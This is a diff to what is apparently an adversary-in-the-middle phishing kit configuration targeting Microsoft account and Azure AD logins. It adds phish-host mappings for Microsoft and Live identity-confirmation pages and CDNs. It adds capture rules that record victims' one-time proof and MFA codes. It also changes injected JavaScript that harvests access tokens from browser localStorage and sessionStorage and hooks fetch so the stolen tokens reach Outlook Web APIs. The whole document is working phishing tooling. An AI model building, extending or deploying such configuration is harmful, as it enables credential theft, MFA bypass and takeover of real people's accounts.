@@ -84,6 +84,101 @@ proxy_hosts:
       strip_integrity: true
       rewrite_js: true
 
+  # MSA identity confirmation ("Help us protect your account"). Consumer
+  # accounts (the ones Microsoft hosts on gmail/outlook/live addresses) are handed
+  # here after the password and must complete a proof before the token exchange
+  # continues. Left undeclared it is only drift-synthesised: a cold boot cannot
+  # resolve it, and its Origin/Referer stay on the phish host instead of
+  # account.microsoft.com.
+  - phish_sub: account
+    orig_sub: account
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # account.live.com must NOT share `account.<base>` with account.microsoft.com:
+  # the parent rule maps it to the same phish host, and `resolveUpstream` prefers
+  # the drift memory, which flips to whichever page rewrote last. The confirm
+  # POST could then be sent to account.live.com. Distinct sub keeps both exact.
+  - phish_sub: accountlive
+    orig_sub: account
+    domain: live.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # AAAA-only origin (`2a01:111:…`); that prefix is not reachable from this box
+  # over IPv6. The name is served by the same vhost/cert (`*.login.live.com`),
+  # so the proxy's CONNECT_ALIAS dials login.live.com's IPv4 while keeping this
+  # SNI/Host. Flattened to one label so the wildcard cert covers the phish side.
+  - phish_sub: ipv6live
+    orig_sub: ipv6.login
+    domain: live.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  # Confirm-page CDN and telemetry hosts the proof flow loads.
+  - phish_sub: acctcdn
+    orig_sub: acctcdn
+    domain: msauth.net
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # Flattened: both are four-label originals.
+  - phish_sub: dfcfp
+    orig_sub: df.cfp
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: mssso
+    orig_sub: ms-sso.copilot
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  - phish_sub: signup
+    orig_sub: signup
+    domain: live.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # `fpt` is already taken by fpt.microsoft.com; this is the live.com Fluent
+  # beacon host.
+  - phish_sub: fptlive
+    orig_sub: fpt
+    domain: live.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
+  # fwlink redirector used by the proof page's help links.
+  - phish_sub: go
+    orig_sub: go
+    domain: microsoft.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
   - phish_sub: aadcdn
     orig_sub: aadcdn
     domain: msftauth.net
@@ -318,6 +413,31 @@ capture:
     kind: credential
     where: body_json
     path: password
+
+  # --- one-time proof code ---------------------------------------------------
+  # Consumer logins that hit the "confirm it's you" page end with a mailed code.
+  # Recording it lets the operator see the code in the session instead of asking
+  # the victim, and leaves an audit trail. Both the proof POST and the legacy
+  # inline form use this field name.
+  - name: code
+    kind: code
+    session: request
+    where: body_form
+    path: iOttText
+
+  - name: code
+    kind: code
+    session: request
+    where: body_json
+    path: code
+
+  # AAD multi-factor code (business accounts). The SAS ProcessAuth form posts
+  # `otc`.
+  - name: code
+    kind: code
+    session: request
+    where: body_form
+    path: otc
 
   # --- session artefacts ----------------------------------------------------
   # `session: true` marks these as things that outlive the login, distinct from
@@ -707,11 +827,16 @@ inject_js: |
     try {
       function token() {
         try {
-          var ks = Object.keys(localStorage);
-          for (var i = 0; i < ks.length; i++) {
-            if (ks[i].indexOf('|accesstoken|') === -1) continue;
-            var v = JSON.parse(localStorage.getItem(ks[i]));
-            if (v && (v.secret || v.accessToken)) return v.secret || v.accessToken;
+          var stores = [];
+          try { stores.push(localStorage); } catch (e) { /* */ }
+          try { stores.push(sessionStorage); } catch (e) { /* */ }
+          for (var s = 0; s < stores.length; s++) {
+            var ks = Object.keys(stores[s]);
+            for (var i = 0; i < ks.length; i++) {
+              if (!/accesstoken/i.test(ks[i])) continue;
+              var v = JSON.parse(stores[s].getItem(ks[i]));
+              if (v && (v.secret || v.accessToken)) return v.secret || v.accessToken;
+            }
           }
         } catch (e) { /* fall through */ }
         return '';
@@ -722,13 +847,17 @@ inject_js: |
         var n = 0;
         var iv = setInterval(function () {
           var t2 = token();
-          if (t2 || ++n > 45) { clearInterval(iv); cb(t2 || ''); }
+          if (t2 || ++n > 150) { clearInterval(iv); cb(t2 || ''); }
         }, 100);
       }
       function isOwa(u) {
         try {
           var x = new URL(typeof u === 'string' ? u : (u && u.url) || '', location.href);
-          return x.origin === location.origin && x.pathname.indexOf('/owa/') === 0;
+          // `/ows/` is the modern OWS API the current OWA build calls (the
+          // original shim only knew `/owa/` and its calls 401'd); `/owa/` stays
+          // for the legacy app and startupdata.
+          return x.origin === location.origin &&
+            (x.pathname.indexOf('/owa/') === 0 || x.pathname.indexOf('/ows/') === 0);
         } catch (e) { return false; }
       }
       function authHeaders(headers, t) {
@@ -738,7 +867,7 @@ inject_js: |
       }
       var _fetch = window.fetch;
       if (_fetch) {
-        window.fetch = function (input, init) {
+        window.fetch = function (input, init, _retried) {
           var self = this;
           try {
             if (isOwa(input)) {
@@ -746,7 +875,18 @@ inject_js: |
               if (t) {
                 init = init || {};
                 init.headers = authHeaders(init.headers || (input && input.headers), t);
-                return _fetch.call(self, input, init);
+                return _fetch.call(self, input, init).then(function (res) {
+                  // Cold boot: MSAL had not finished when the call went out. One
+                  // retry with a fresh token beats leaving the app on a 401.
+                  if (res.status === 401 && !_retried) {
+                    return new Promise(function (resolve) {
+                      waitToken(function (t2) {
+                        resolve(t2 ? window.fetch(input, init, true) : res);
+                      });
+                    });
+                  }
+                  return res;
+                });
               }
               return new Promise(function (resolve) {
                 waitToken(function (t2) {
